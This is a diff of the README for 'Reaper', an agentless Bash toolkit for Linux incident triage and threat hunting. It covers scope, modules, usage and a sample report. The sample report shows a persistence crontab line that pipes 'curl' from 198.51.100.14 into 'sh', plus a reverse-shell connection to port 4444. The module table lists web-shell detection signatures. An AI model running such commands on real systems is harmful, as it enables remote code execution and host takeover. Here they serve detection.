@@ -1,65 +1,64 @@
 # Reaper
 
-> **Advanced Linux Threat Hunting & Incident Response Framework**
+> **Agentless Linux Live-Response Triage & Post-Exploitation Threat Hunting Toolkit**
 
 [![License: MIT](https://img.shields.io/badge/License-MIT-yellow.svg)](LICENSE)
 [![Shell: Bash](https://img.shields.io/badge/Shell-Bash%204%2B-green.svg)](https://www.gnu.org/software/bash/)
 [![Platform: Linux](https://img.shields.io/badge/Platform-Linux-blue.svg)](https://kernel.org)
-[![Category: Blue Team](https://img.shields.io/badge/Category-Blue%20Team%20%7C%20DFIR-red.svg)](#)
-[![Homelab Integration](https://img.shields.io/badge/Integrated-Security%20Operations%20Homelab-blueviolet.svg)](https://github.com/ComradeCosmos/security-operations-homelab)
+[![Category: Blue Team / DFIR](https://img.shields.io/badge/Category-Blue%20Team%20%7C%20DFIR-red.svg)](#)
 
-Reaper is an enterprise-grade Linux threat hunting and incident response framework built entirely in Bash. It provides security analysts with a modular, menu-driven toolkit to rapidly detect threats, investigate anomalies, and generate structured reports — all without installing heavyweight agents or external daemon dependencies.
+**Reaper** is a lightweight, agentless Linux live-response and threat-hunting toolkit written in pure Bash. Designed for incident responders, SOC analysts, and system administrators, Reaper automates forensic artifact extraction and anomaly detection across running processes, network sockets, persistence hooks, and system configurations—without installing external daemons or heavy runtime dependencies.
 
 ---
 
-## Homelab Ecosystem Integration (Project 3)
+## Threat Model & Operational Scope
 
-Reaper serves as **Project 3: Linux Threat Hunting & Live DFIR** within the **[Unified Security Operations Center (SOC) & Cloud Defense Homelab](https://github.com/ComradeCosmos/security-operations-homelab)**:
+In production security operations, no single tool fits all scenarios. Reaper is purpose-built for scenarios where deploying a commercial EDR agent is impractical, forbidden, or too late:
 
 ```
-[ Homelab Master Orchestrator (homelab_orchestrator.py) ]
-    ├── Project 1: Cloud IR Toolkit (stratus-ir) ──────► Cloud Containment & Forensics
-    ├── Project 2: Detection Pipeline ──────────────────► Sigma CI/CD to SIEM
-    ├── Project 3: Reaper (Linux Threat Hunter) ────────► Agentless Host Live Triage & Memory Audit
-    ├── Project 4: Cloud GRC Collector ─────────────────► CIS AWS & SOC 2 Compliance
-    └── Project 5: Malware Sandbox ─────────────────────► Static Windows PE & YARA Triage
++-----------------------------------------------------------------------------------+
+|                                OPERATIONAL SCOPE                                  |
++-----------------------------------------------------------------------------------+
+|  [+] PRIMARY USE CASES                            [-] EXPLICIT NON-GOALS            |
+|  ────────────────────                             ─────────────────────           |
+|  • Emergency incident response triage             • Continuous kernel event       |
+|  • Air-gapped or unmonitored Linux servers          streaming (eBPF / auditd)     |
+|  • Commodity malware & cryptominer discovery      • Deep memory dump acquisition  |
+|  • Collegiate Cyber Defense (CCDC) & CTF defense    (use LiME / Volatility)       |
+|  • Baseline audits for minimal VPS / homelabs     • Kernel-mode LKM rootkit       |
+|  • Rapid staging before full forensic imaging       detection (if syscalls hooked)|
++-----------------------------------------------------------------------------------+
 ```
 
-### Role in the Defense Lifecycle:
-* **Host Live Response:** Provides rapid, agentless triage when an alert triggers on Linux servers, container hosts, or Active Directory Samba micro-VMs (`AD-DC01`).
-* **SIEM Forwarding:** Emits grepable, timestamped quick-triage logs directly consumable by SIEM ingest pipelines (Wazuh, Elasticsearch, or Splunk).
-* **Memory & Persistence Audit:** Inspects `/proc` for unlinked deleted binaries, audits crontabs and systemd unit files, flags shells spawned under web users (`www-data`, `nginx`), and validates package binaries against `dpkg -V` / `rpm -Va`.
+### Detection Strengths vs. Known Limitations
+
+| Capability | How Reaper Detects It | Real-World Tradeoff & Limitations |
+| :--- | :--- | :--- |
+| **Unlinked In-Memory Binaries** | Queries `/proc/[0-9]*/exe` via `readlink` looking for ` (deleted)` tags. | Highly effective against commodity droppers that delete themselves from `/tmp`. May flag legitimate long-running daemons after package updates before service restart. |
+| **Web Shells & RCE Spawns** | Scans `ps -ef` for shell/interpreter binaries (`bash`, `nc`, `python`) spawned under web-server UIDs (`www-data`, `nginx`, `apache`). | Rapidly flags unauthorized web compromise; does not detect in-process module-based execution that avoids spawning subshells. |
+| **Persistence Mechanisms** | Recursively audits `/etc/cron*`, `/var/spool/cron`, systemd service unit `ExecStart` directives, and `.bashrc` profile hooks. | Detects standard cron/service hooks; custom timer units or unconventional file triggers require manual analyst inspection. |
+| **Userland Rootkits & Tampering** | Audits `/etc/ld.so.preload` and verifies core system package checksums via `dpkg -V` and `rpm -Va`. | Detects shared-library injection and modified system binaries (`ps`, `ls`, `login`); cannot detect kernel-space (Ring 0) rootkits hiding from userspace. |
+| **Network Sockets & Reverse Shells** | Queries `ss` / `netstat` for sockets bound to common offensive ports and flags active connections tied to shell processes. | Catches common reverse shells; adversaries tunneling C2 over port 443 (HTTPS) or DNS require deep packet inspection / proxy telemetry. |
 
 ---
 
-## Operational Reality & Production Context
+## Module Architecture
 
-* **For quick manual triage, homelabs, VPS maintenance, and CTFs:** Yes, it works. It saves you 20 minutes of typing manual grep, ps, and find commands.
-* **For production security or stopping skilled attackers:** No. You would pair or replace this with continuous kernel-level instrumentation such as osquery / FleetDM, Wazuh, Falco / Tetragon (eBPF), or a commercial EDR.
+Reaper executes a modular telemetry collection pipeline:
 
----
-
-## Key Design Principles
-
-* **Portability** — Written in pure Bash with minimal external dependencies.
-* **Modularity** — Run individual telemetry sweeps or a full system scan.
-* **Structured Output** — Generates timestamped plain-text and structured JSON reports.
-* **SIEM Integration** — Included quick triage tool produces grepable timestamped log output.
-
----
-
-## Features & Detection Capabilities
-
-| Module | Hunt Area & Details |
-|--------|----------------------|
-| **System Info Baseline** | Basic OS profile metadata, uptime, user accounts audit, and passwordless password checks. |
-| **Process & Memory Analysis** | Executables running in RAM that are deleted from disk, masquerading binary names, miner keywords, and shell utilities spawned by web server users. |
-| **Network Forensics** | Sockets listening, suspect active connections (common reverse shell ports), promiscuous interface sniffer checks, and hosts file overrides. |
-| **Authentication Audit** | SSH brute-force analysis, successful logins, passwordless sudo rules, and user `.ssh/authorized_keys` permission integrity. |
-| **Malware & Web Shell Scanning** | Web shell filenames and file signature content matches (e.g. `eval(base64_decode`) in common web roots, and obfuscated base64 processes. |
-| **Privilege Escalation Vector Audit** | Linux capabilities, docker/lxd group memberships, NFS `no_root_squash` configurations, and SUID GTFObins audit. |
-| **Live Monitor Dashboard** | Real-time monitoring of CPU load, memory utilization, network sockets counts, and tailed authentication event logs. |
-| **IOC Hunting** | Automated verification of active connections and process binary hashes against signature blacklists (`malicious_ips.txt`, `malicious_hashes.txt`). |
+| Module | Script File | Target Artifacts & Detection Logic |
+| :--- | :--- | :--- |
+| **System Info Baseline** | `modules/system_info.sh` | Host identity, kernel version, uptime, user accounts, and passwordless root accounts. |
+| **Process & Memory Analysis** | `modules/process_analysis.sh` | In-memory deleted executables (`/proc/*/exe`), web-user shell parentage, CPU miner anomalies (`>50%`), and masqueraded process names (`.` or space prefixes). |
+| **Network Forensics** | `modules/network_forensics.sh` | Active/listening TCP/UDP sockets, shell-bound network connections, promiscuous interfaces (sniffers), and static `/etc/hosts` redirects. |
+| **Authentication Audit** | `modules/auth_analysis.sh` | SSH authentication logs, sudoers passwordless rules (`NOPASSWD`), and `.ssh/authorized_keys` permission integrity across all users. |
+| **Persistence Detection** | `modules/persistence_detection.sh` | All user and system crontabs, user-defined systemd service units, and global `/etc/profile.d/` shell execution hooks. |
+| **Filesystem Hunting** | `modules/filesystem_hunt.sh` | World-writable directories, SUID/SGID binaries, hidden directories in `/tmp` and `/dev/shm`, and recent executable modifications. |
+| **Malware & Web Shells** | `modules/malware_ioc.sh` | Web-root regex signatures (`eval(base64_decode`, `system($_GET)`), known web shell filenames, and encoded base64 process execution. |
+| **Privilege Escalation Audit** | `modules/privesc_analysis.sh` | Linux ambient capabilities (`cap_setuid`), SUID GTFObins audit, Docker/LXD group memberships, and NFS `no_root_squash` mounts. |
+| **Rootkit & Kernel Check** | `modules/rootkit_check.sh` | `/etc/ld.so.preload` inspection, `/proc/modules` known rootkit signatures (Diamorphine, Reptile), and package manager binary verification (`dpkg -V` / `rpm -Va`). |
+| **IOC Hunting Engine** | `modules/ioc_hunt.sh` | Computes SHA-256 hashes of running binaries against `iocs/malicious_hashes.txt` and cross-references active connections against `iocs/malicious_ips.txt`. |
+| **Live Monitor Console** | `modules/live_monitor.sh` | Real-time console tracking of CPU load, memory utilization, listening socket counts, and tailed authentication log events. |
 
 ---
 
@@ -67,21 +66,21 @@ Reaper serves as **Project 3: Linux Threat Hunting & Live DFIR** within the **[U
 
 ```
 Reaper/
-├── reaper.sh                 # Main entry point and orchestrator
-├── install.sh                # Dependency verifier and configuration helper
-├── LICENSE                   # MIT License file
-├── README.md                 # Technical documentation (this file)
-├── baseline/                 # Baseline comparison files snapshot
-├── reports/                  # Scan outputs (.txt and .json reports)
-├── logs/                     # Operational audit log files
-├── iocs/                     # IOC databases
-│   ├── malicious_hashes.txt  # Blacklisted file signatures
-│   └── malicious_ips.txt     # Blacklisted command-and-control IPs
-├── tools/                    # Support scripts & utilities
-│   ├── generate_baseline.sh  # System baseline snapshot creator
-│   ├── quick_triage.sh       # Fast SIEM-friendly CLI triage script
-│   └── demo_test.sh          # Benign threat anomaly simulator
-└── modules/                  # Main modular execution engines
+├── reaper.sh                 # Master CLI orchestrator & interactive dashboard
+├── install.sh                # Environment dependency verification helper
+├── LICENSE                   # MIT License
+├── README.md                 # Technical documentation & operational guide
+├── baseline/                 # Host baseline snapshot files
+├── reports/                  # Timestamped plain-text and structured JSON scan outputs
+├── logs/                     # Execution audit logs
+├── iocs/                     # Threat intelligence indicator blacklists
+│   ├── malicious_hashes.txt  # Blacklisted SHA-256 process hashes
+│   └── malicious_ips.txt     # Blacklisted C2 IPv4 addresses
+├── tools/                    # Support utilities & automation scripts
+│   ├── generate_baseline.sh  # Baseline state snapshot generator
+│   ├── quick_triage.sh       # Fast SIEM-friendly CLI triage utility
+│   └── demo_test.sh          # Benign anomaly generator for validation
+└── modules/                  # Modular hunting engines
     ├── system_info.sh
     ├── process_analysis.sh
     ├── network_forensics.sh
@@ -97,43 +96,74 @@ Reaper/
 
 ---
 
-## Installation & Verification
+## Usage Guide
 
-Audit system dependencies and set up paths:
+### Prerequisites
+Reaper requires a standard Linux distribution (Ubuntu, Debian, RHEL, CentOS, Rocky, Alpine) with Bash 4.0+ and root privileges (`sudo`):
 ```bash
 sudo ./install.sh
 ```
 
----
-
-## Usage Guide
-
-### Interactive Console Mode
-Start the interactive dashboard menu framework:
+### 1. Interactive Console Mode
+Launches the curses-style terminal dashboard menu to execute individual modules or targeted sweeps:
 ```bash
 sudo ./reaper.sh
 ```
 
-### Headless & Non-Interactive Mode
-To run a full sweep scan automatically (ideal for cron tasks or automated deployment):
+### 2. Headless Full Sweep (Ideal for Cron or Automated Scans)
+Executes all detection modules non-interactively and writes reports to `reports/`:
 ```bash
 sudo ./reaper.sh --all
 ```
 
-To run the lightweight quick triage utility directly:
+### 3. Fast SIEM Triage Mode
+Executes a rapid, lightweight triage check designed for forwarding directly into SIEM pipelines:
 ```bash
 sudo ./reaper.sh --triage
 ```
 
-### Anomaly Simulation Mode (Demo testing)
-Reaper includes a benign threat simulator to showcase detection alerts:
+---
+
+## Anomaly Simulation & Detection Verification
+
+Reaper includes a benign threat simulator (`demo_test.sh`) to safely generate observable artifacts (benign `/tmp` executables, cron entries, mock base64 parameters) and verify detector response:
+
 ```bash
-# Spin up temporary mock anomalies (benign tmp files, cron hooks, base64 args)
+# 1. Spin up temporary benign anomalies
 sudo ./tools/demo_test.sh --start
 
-# Run scans or view dashboard menu to inspect the alert logs.
-# ...
+# 2. Run Reaper scan to observe findings
+sudo ./reaper.sh --triage
 
-# Remove all temporary modifications cleanly
+# 3. Clean up all temporary modifications cleanly
 sudo ./tools/demo_test.sh --cleanup
 ```
+
+---
+
+## Sample Triage Output
+
+```
+=============================================================================
+  REAPER - LINUX THREAT HUNTING & LIVE TRIAGE REPORT
+=============================================================================
+[+] Target Host : target-srv01 (Linux 6.8.0-45-generic x86_64)
+[+] Scan Time   : 2026-11-24 02:40:15 UTC
+[+] Run Mode    : SIEM Quick Triage
+
+[!] HIGH     : Deleted executables running in memory detected:
+               -> /tmp/.miner (deleted) [PID: 4192]
+[!] CRITICAL : Active network connections associated with shell or interpreter binaries:
+               -> tcp  ESTAB  0  0  192.168.56.101:43920 -> 198.51.100.14:4444 (users:(("bash",pid=4210,fd=3)))
+[!] HIGH     : Suspicious crontab entry detected in /etc/cron.d/sync_service:
+               -> * * * * * root /bin/bash -c "curl -s http://198.51.100.14/beacon | sh"
+[+] SUCCESS  : /etc/ld.so.preload is not present (normal configuration).
+[+] SUCCESS  : Critical system package binaries passed integrity checks (dpkg -V).
+=============================================================================
+```
+
+---
+
+## License
+
+Distributed under the MIT License. See [LICENSE](LICENSE) for details.
